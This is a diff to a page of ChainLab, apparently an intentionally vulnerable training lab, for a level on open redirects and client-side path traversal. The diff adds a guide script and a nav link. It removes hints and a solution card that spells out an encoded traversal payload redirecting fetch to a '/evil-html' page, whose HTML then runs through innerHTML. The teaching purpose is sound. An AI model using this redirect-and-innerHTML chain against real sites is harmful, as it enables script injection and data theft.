@@ -6,6 +6,7 @@
   <meta name="robots" content="noindex">
   <title>Level 10 · Open redirect + CSPT · ChainLab</title>
   <link rel="stylesheet" href="/assets/styles.css">
+  <script src="/assets/guide.js" defer></script>
   <script type="module" src="/assets/level10.js"></script>
 </head>
 <body>
@@ -23,6 +24,7 @@
       <a href="/coop">9 · COOP</a>
       <a href="/level10" aria-current="page">10 · Redirect</a>
       <a href="/hard">Hard track</a>
+      <a href="/northstar">Northstar</a>
       <a href="/fixes">Fixes</a>
     </nav>
   </header>
@@ -68,22 +70,7 @@ preview.innerHTML = await response.text();</pre>
       <ol id="log" class="log"></ol>
     </section>
 
-    <details class="card">
-      <summary>Hints</summary>
-      <ol>
-        <li>Redirect parameters usually appear as <code>url</code>, <code>next</code>, <code>to</code>, <code>returnTo</code>, <code>continue</code>, or <code>redirect</code>.</li>
-        <li>One helper takes any absolute URL. Another checks only the first character — <code>startsWith('/')</code> still allows <code>//host</code>.</li>
-        <li><code>fetch</code> follows redirects by default. Traverse to the open redirect and pass your destination in the <code>url</code> query.</li>
-        <li>The sibling origin serves a proof page at <code>/evil-html</code> with permissive CORS.</li>
-      </ol>
-    </details>
-
-    <details class="card">
-      <summary>Solution</summary>
-      <p>Input: <code>..%2fredirect?url=http%3A%2F%2Flocalhost%3A57464%2Fevil-html</code></p>
-      <p>The encoded slashes pass the client path check. The server decodes them to <code>/api/redirect</code>, which sends a <code>302</code> to the sibling origin. The fetch follows it, reads the CORS-allowed HTML, and the viewer inserts it with <code>innerHTML</code>; the error handler runs in the app origin and reports the flag.</p>
-      <p>The <code>/api/return?to=//localhost:57464/evil-html</code> variant works too: the first-character check accepts the protocol-relative URL.</p>
-    </details>
+    <section class="card guide-panel" id="guide" data-level="level10"></section>
   </main>
   <footer class="lab-footer">ChainLab is an intentionally vulnerable training app. Keep it on localhost; never expose it to a network you do not control.</footer>
 </body>
